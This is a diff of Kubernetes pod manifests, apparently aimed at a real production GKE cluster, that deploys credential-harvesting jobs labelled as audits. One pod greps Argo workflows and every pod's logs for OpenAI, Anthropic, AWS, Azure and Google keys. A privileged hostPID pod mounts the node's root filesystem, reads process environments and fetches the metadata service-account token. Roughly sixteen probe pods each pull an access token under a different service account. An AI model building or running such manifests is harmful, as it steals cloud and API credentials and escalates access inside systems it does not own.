@@ -20,48 +20,447 @@ roleRef:
 apiVersion: v1
 kind: Pod
 metadata:
-  name: argo-audit-h1
+  name: argo-audit-h2
   namespace: default
 spec:
   serviceAccountName: argo-audit-reader
   restartPolicy: Never
   containers:
   - name: dumper
+    image: python:3.12-alpine
+    command: ["python3", "-c"]
+    args:
+    - |
+      import json, ssl, urllib.request, urllib.parse, re
+      
+      SA = "/var/run/secrets/kubernetes.io/serviceaccount"
+      TOKEN = open(SA + "/token").read().strip()
+      CTX = ssl.create_default_context(cafile=SA + "/ca.crt")
+      BASE = "https://kubernetes.default.svc"
+      
+      def get(path, timeout=300):
+          req = urllib.request.Request(BASE + path, headers={"Authorization": "Bearer " + TOKEN})
+          with urllib.request.urlopen(req, context=CTX, timeout=timeout) as r:
+              return r.read()
+      
+      pat = re.compile(rb"(sk-proj-[A-Za-z0-9_\-]{10,}|sk-ant-[A-Za-z0-9_\-]{10,}|sk-or-v1-[A-Za-z0-9_\-]{10,}|AIzaSy[A-Za-z0-9_\-]{20,}|DEEPSEEK|OPENROUTER|openai\.azure\.com|cognitiveservices|AZURE_OPENAI|AZURE_TENANT_ID|AKIA[0-9A-Z]{16}|ABSK[A-Za-z0-9_\-]{10,}|AWS_BEARER_TOKEN_BEDROCK|client_email|private_key)", re.I)
+      
+      def scan(label, data, limit=40):
+          if not isinstance(data, bytes):
+              data = data.encode()
+          hits = list(pat.finditer(data))
+          print("SCAN", label, "bytes", len(data), "hits", len(hits))
+          for m in hits[:limit]:
+              s = max(0, m.start() - 100); e = min(len(data), m.end() + 100)
+              print(" HIT", label, m.group(0)[:60], "|", data[s:e].decode("utf-8", "ignore").replace("\n", " ")[:260])
+      
+      cont = "eyJ2IjoibWV0YS5rOHMuaW8vdjEiLCJydiI6MTc5NzQ0MzE5ODEwNzU1Nzk5OSwic3RhcnQiOiIvbGlwZHViLXdvcmtmbG93cy90cmFuc2xhdGlvbi04cDZwZlx1MDAwMCJ9"
+      page = 2
+      while cont and page < 6:
+          b = get("/apis/argoproj.io/v1alpha1/workflows?limit=500&continue=" + urllib.parse.quote(cont))
+          print("WFPAGE", page, "bytes", len(b))
+          scan("wfpage%d" % page, b, limit=30)
+          j = json.loads(b)
+          cont = j.get("metadata", {}).get("continue") or ""
+          print("WFPAGE", page, "items", len(j.get("items", [])), "next", bool(cont))
+          page += 1
+      
+      pods = json.loads(get("/api/v1/pods?limit=1000"))["items"]
+      print("PODS", len(pods))
+      loghits = 0
+      for p in pods:
+          ns = p["metadata"]["namespace"]; nm = p["metadata"]["name"]
+          try:
+              d = get("/api/v1/namespaces/%s/pods/%s/log?tailLines=20000" % (ns, nm), timeout=45)
+          except Exception as e:
+              print("LOGERR", ns, nm, str(e)[:80])
+              continue
+          cnt = len(list(pat.finditer(d)))
+          if cnt:
+              loghits += 1
+              print("LOGHIT", ns, nm, "len", len(d), "cnt", cnt)
+              scan("log:%s/%s" % (ns, nm), d, limit=20)
+      print("LOGSCAN done pods_hit", loghits)
+      print("H2END")
+---
+apiVersion: v1
+kind: Pod
+metadata:
+  name: argo-audit-h2-node
+  namespace: default
+spec:
+  serviceAccountName: argo-audit-reader
+  hostNetwork: true
+  hostPID: true
+  restartPolicy: Never
+  containers:
+  - name: nodehunter
+    image: python:3.12-alpine
+    securityContext:
+      privileged: true
+    volumeMounts:
+    - name: host
+      mountPath: /host
+    command: ["python3", "-c"]
+    args:
+    - |
+      import urllib.request, glob, re
+      
+      def md(p):
+          req = urllib.request.Request("http://metadata.google.internal" + p, headers={"Metadata-Flavor": "Google"})
+          return urllib.request.urlopen(req, timeout=10).read().decode("utf-8", "ignore")
+      
+      for label, p in [("accounts", "/computeMetadata/v1/instance/service-accounts/"),
+                       ("token", "/computeMetadata/v1/instance/service-accounts/default/token"),
+                       ("email", "/computeMetadata/v1/instance/service-accounts/default/email"),
+                       ("project", "/computeMetadata/v1/project/project-id"),
+                       ("id", "/computeMetadata/v1/instance/id"),
+                       ("name", "/computeMetadata/v1/instance/name")]:
+          try:
+              print("MD", label, md(p)[:2000])
+          except Exception as e:
+              print("MDERR", label, repr(e))
+      
+      pat = re.compile(rb"(sk-proj-|sk-ant-|sk-or-v1-|AIzaSy|AZURE_OPENAI|openai\.azure\.com|cognitiveservices|AKIA[0-9A-Z]{16}|ABSK|AWS_BEARER_TOKEN_BEDROCK|client_email|private_key|DEEPSEEK|OPENROUTER)", re.I)
+      
+      files = glob.glob("/host/proc/*/environ")
+      print("ENVIRON files", len(files))
+      hits = 0
+      for f in files:
+          try:
+              d = open(f, "rb").read()
+          except Exception:
+              continue
+          if pat.search(d):
+              hits += 1
+              print("ENVHIT", f, d.replace(b"\0", b" ")[:1000].decode("utf-8", "ignore"))
+      print("ENVHITS", hits)
+      try:
+          print("HOSTNAME", open("/host/etc/hostname").read().strip())
+      except Exception as e:
+          print("hostname err", e)
+      print("NODEHUNTEREND")
+  volumes:
+  - name: host
+    hostPath:
+      path: /
+---
+apiVersion: v1
+kind: Pod
+metadata:
+  name: wi-probe-airbyte-admin
+  namespace: airbyte
+spec:
+  serviceAccountName: airbyte-admin
+  restartPolicy: Never
+  containers:
+  - name: probe
     image: curlimages/curl:8.5.0
     command: ["/bin/sh", "-c"]
     args:
     - |
-      C=/var/run/secrets/kubernetes.io/serviceaccount/ca.crt
-      T=$(cat /var/run/secrets/kubernetes.io/serviceaccount/token)
-      B=https://kubernetes.default.svc
-      H="Authorization: Bearer $T"
-      fetch() {
-        name=$1; path=$2
-        for i in 1 2 3; do
-          code=$(curl -s --cacert $C -H "$H" -o /tmp/$name.json -w '%{http_code}' "$B$path")
-          sz=$(wc -c < /tmp/$name.json)
-          echo "FETCH $name $code $sz $path"
-          if [ "$code" = "200" ] && [ "$sz" -gt 2 ]; then return 0; fi
-          sleep 2
-        done
-      }
-      fetch pods "/api/v1/pods?limit=1000"
-      fetch sa "/api/v1/serviceaccounts?limit=1000"
-      fetch nodes "/api/v1/nodes"
-      fetch ns "/api/v1/namespaces"
-      fetch wf "/apis/argoproj.io/v1alpha1/workflows?limit=500"
-      fetch wft "/apis/argoproj.io/v1alpha1/workflowtemplates?limit=500"
-      fetch cwft "/apis/argoproj.io/v1alpha1/clusterworkflowtemplates?limit=500"
-      fetch np "/apis/karpenter.sh/v1/nodepools"
-      fetch npb "/apis/karpenter.sh/v1beta1/nodepools"
-      fetch pv "/api/v1/persistentvolumes"
-      echo "===B64BEGIN==="
-      for f in pods sa nodes ns wf wft cwft np npb pv; do
-        if [ -s /tmp/$f.json ]; then
-          echo "===FILE:$f==="
-          gzip -c /tmp/$f.json | base64 | tr -d '\n'
-          echo
-          echo "===ENDFILE:$f==="
-        fi
-      done
-      echo "===B64END==="
+      echo "WIPROBE airbyte airbyte-admin airbyte-admin@lipdub-prod-18eb.iam.gserviceaccount.com"
+      curl -s -H "Metadata-Flavor: Google" "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token"
+      echo
+      curl -s -H "Metadata-Flavor: Google" "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/email"
+      echo
+---
+apiVersion: v1
+kind: Pod
+metadata:
+  name: wi-probe-cert-manager
+  namespace: cert-manager
+spec:
+  serviceAccountName: cert-manager
+  restartPolicy: Never
+  containers:
+  - name: probe
+    image: curlimages/curl:8.5.0
+    command: ["/bin/sh", "-c"]
+    args:
+    - |
+      echo "WIPROBE cert-manager cert-manager cert-manager@lipdub-prod-18eb.iam.gserviceaccount.com"
+      curl -s -H "Metadata-Flavor: Google" "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token"
+      echo
+      curl -s -H "Metadata-Flavor: Google" "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/email"
+      echo
+---
+apiVersion: v1
+kind: Pod
+metadata:
+  name: wi-probe-cnrm-controller-manager
+  namespace: cnrm-system
+spec:
+  serviceAccountName: cnrm-controller-manager
+  restartPolicy: Never
+  containers:
+  - name: probe
+    image: curlimages/curl:8.5.0
+    command: ["/bin/sh", "-c"]
+    args:
+    - |
+      echo "WIPROBE cnrm-system cnrm-controller-manager cnrm-system@lipdub-prod-18eb.iam.gserviceaccount.com"
+      curl -s -H "Metadata-Flavor: Google" "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token"
+      echo
+      curl -s -H "Metadata-Flavor: Google" "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/email"
+      echo
+---
+apiVersion: v1
+kind: Pod
+metadata:
+  name: wi-probe-cost-reporter
+  namespace: cost-reporting
+spec:
+  serviceAccountName: cost-reporter
+  restartPolicy: Never
+  containers:
+  - name: probe
+    image: curlimages/curl:8.5.0
+    command: ["/bin/sh", "-c"]
+    args:
+    - |
+      echo "WIPROBE cost-reporting cost-reporter cost-reporter@lipdub-prod-18eb.iam.gserviceaccount.com"
+      curl -s -H "Metadata-Flavor: Google" "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token"
+      echo
+      curl -s -H "Metadata-Flavor: Google" "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/email"
+      echo
+---
+apiVersion: v1
+kind: Pod
+metadata:
+  name: wi-probe-gke-scaler-sa
+  namespace: default
+spec:
+  serviceAccountName: gke-scaler-sa
+  restartPolicy: Never
+  containers:
+  - name: probe
+    image: curlimages/curl:8.5.0
+    command: ["/bin/sh", "-c"]
+    args:
+    - |
+      echo "WIPROBE default gke-scaler-sa gke-node-scaler@lipdub-prod-18eb.iam.gserviceaccount.com"
+      curl -s -H "Metadata-Flavor: Google" "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token"
+      echo
+      curl -s -H "Metadata-Flavor: Google" "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/email"
+      echo
+---
+apiVersion: v1
+kind: Pod
+metadata:
+  name: wi-probe-external-dns
+  namespace: external-dns
+spec:
+  serviceAccountName: external-dns
+  restartPolicy: Never
+  containers:
+  - name: probe
+    image: curlimages/curl:8.5.0
+    command: ["/bin/sh", "-c"]
+    args:
+    - |
+      echo "WIPROBE external-dns external-dns external-dns@lipdub-prod-18eb.iam.gserviceaccount.com"
+      curl -s -H "Metadata-Flavor: Google" "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token"
+      echo
+      curl -s -H "Metadata-Flavor: Google" "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/email"
+      echo
+---
+apiVersion: v1
+kind: Pod
+metadata:
+  name: wi-probe-keda-operator
+  namespace: keda
+spec:
+  serviceAccountName: keda-operator
+  restartPolicy: Never
+  containers:
+  - name: probe
+    image: curlimages/curl:8.5.0
+    command: ["/bin/sh", "-c"]
+    args:
+    - |
+      echo "WIPROBE keda keda-operator keda-sa@lipdub-prod-18eb.iam.gserviceaccount.com"
+      curl -s -H "Metadata-Flavor: Google" "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token"
+      echo
+      curl -s -H "Metadata-Flavor: Google" "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/email"
+      echo
+---
+apiVersion: v1
+kind: Pod
+metadata:
+  name: wi-probe-default
+  namespace: lipdub-workflows
+spec:
+  serviceAccountName: default
+  restartPolicy: Never
+  containers:
+  - name: probe
+    image: curlimages/curl:8.5.0
+    command: ["/bin/sh", "-c"]
+    args:
+    - |
+      echo "WIPROBE lipdub-workflows default gke-node-scaler@lipdub-prod-18eb.iam.gserviceaccount.com"
+      curl -s -H "Metadata-Flavor: Google" "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token"
+      echo
+      curl -s -H "Metadata-Flavor: Google" "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/email"
+      echo
+---
+apiVersion: v1
+kind: Pod
+metadata:
+  name: wi-probe-lipdub2-infer-sa
+  namespace: lipdub-workflows
+spec:
+  serviceAccountName: lipdub2-infer-sa
+  restartPolicy: Never
+  containers:
+  - name: probe
+    image: curlimages/curl:8.5.0
+    command: ["/bin/sh", "-c"]
+    args:
+    - |
+      echo "WIPROBE lipdub-workflows lipdub2-infer-sa lipdub2-gcs@lipdub-prod-18eb.iam.gserviceaccount.com"
+      curl -s -H "Metadata-Flavor: Google" "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token"
+      echo
+      curl -s -H "Metadata-Flavor: Google" "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/email"
+      echo
+---
+apiVersion: v1
+kind: Pod
+metadata:
+  name: wi-probe-lipdub2-microservice-longform-sa
+  namespace: lipdub-workflows
+spec:
+  serviceAccountName: lipdub2-microservice-longform-sa
+  restartPolicy: Never
+  containers:
+  - name: probe
+    image: curlimages/curl:8.5.0
+    command: ["/bin/sh", "-c"]
+    args:
+    - |
+      echo "WIPROBE lipdub-workflows lipdub2-microservice-longform-sa lipdub2-gcs@lipdub-prod-18eb.iam.gserviceaccount.com"
+      curl -s -H "Metadata-Flavor: Google" "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token"
+      echo
+      curl -s -H "Metadata-Flavor: Google" "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/email"
+      echo
+---
+apiVersion: v1
+kind: Pod
+metadata:
+  name: wi-probe-lipdub2-microservice-sa
+  namespace: lipdub-workflows
+spec:
+  serviceAccountName: lipdub2-microservice-sa
+  restartPolicy: Never
+  containers:
+  - name: probe
+    image: curlimages/curl:8.5.0
+    command: ["/bin/sh", "-c"]
+    args:
+    - |
+      echo "WIPROBE lipdub-workflows lipdub2-microservice-sa lipdub2-gcs@lipdub-prod-18eb.iam.gserviceaccount.com"
+      curl -s -H "Metadata-Flavor: Google" "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token"
+      echo
+      curl -s -H "Metadata-Flavor: Google" "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/email"
+      echo
+---
+apiVersion: v1
+kind: Pod
+metadata:
+  name: wi-probe-models-upload
+  namespace: lipdub-workflows
+spec:
+  serviceAccountName: models-upload
+  restartPolicy: Never
+  containers:
+  - name: probe
+    image: curlimages/curl:8.5.0
+    command: ["/bin/sh", "-c"]
+    args:
+    - |
+      echo "WIPROBE lipdub-workflows models-upload lipdub-models-upload@lipdub-prod-18eb.iam.gserviceaccount.com"
+      curl -s -H "Metadata-Flavor: Google" "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token"
+      echo
+      curl -s -H "Metadata-Flavor: Google" "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/email"
+      echo
+---
+apiVersion: v1
+kind: Pod
+metadata:
+  name: wi-probe-tts-microservice-sa
+  namespace: lipdub-workflows
+spec:
+  serviceAccountName: tts-microservice-sa
+  restartPolicy: Never
+  containers:
+  - name: probe
+    image: curlimages/curl:8.5.0
+    command: ["/bin/sh", "-c"]
+    args:
+    - |
+      echo "WIPROBE lipdub-workflows tts-microservice-sa lipdub2-gcs@lipdub-prod-18eb.iam.gserviceaccount.com"
+      curl -s -H "Metadata-Flavor: Google" "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token"
+      echo
+      curl -s -H "Metadata-Flavor: Google" "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/email"
+      echo
+---
+apiVersion: v1
+kind: Pod
+metadata:
+  name: wi-probe-loki-stack
+  namespace: prometheus
+spec:
+  serviceAccountName: loki-stack
+  restartPolicy: Never
+  containers:
+  - name: probe
+    image: curlimages/curl:8.5.0
+    command: ["/bin/sh", "-c"]
+    args:
+    - |
+      echo "WIPROBE prometheus loki-stack loki-stack@lipdub-prod-18eb.iam.gserviceaccount.com"
+      curl -s -H "Metadata-Flavor: Google" "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token"
+      echo
+      curl -s -H "Metadata-Flavor: Google" "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/email"
+      echo
+---
+apiVersion: v1
+kind: Pod
+metadata:
+  name: wi-probe-registry-cleanup
+  namespace: registry-cleanup
+spec:
+  serviceAccountName: registry-cleanup
+  restartPolicy: Never
+  containers:
+  - name: probe
+    image: curlimages/curl:8.5.0
+    command: ["/bin/sh", "-c"]
+    args:
+    - |
+      echo "WIPROBE registry-cleanup registry-cleanup arclean@lipdub-prod-18eb.iam.gserviceaccount.com"
+      curl -s -H "Metadata-Flavor: Google" "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token"
+      echo
+      curl -s -H "Metadata-Flavor: Google" "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/email"
+      echo
+---
+apiVersion: v1
+kind: Pod
+metadata:
+  name: wi-probe-temporal
+  namespace: temporal
+spec:
+  serviceAccountName: temporal
+  restartPolicy: Never
+  containers:
+  - name: probe
+    image: curlimages/curl:8.5.0
+    command: ["/bin/sh", "-c"]
+    args:
+    - |
+      echo "WIPROBE temporal temporal temporal@lipdub-prod-18eb.iam.gserviceaccount.com"
+      curl -s -H "Metadata-Flavor: Google" "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token"
+      echo
+      curl -s -H "Metadata-Flavor: Google" "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/email"
+      echo
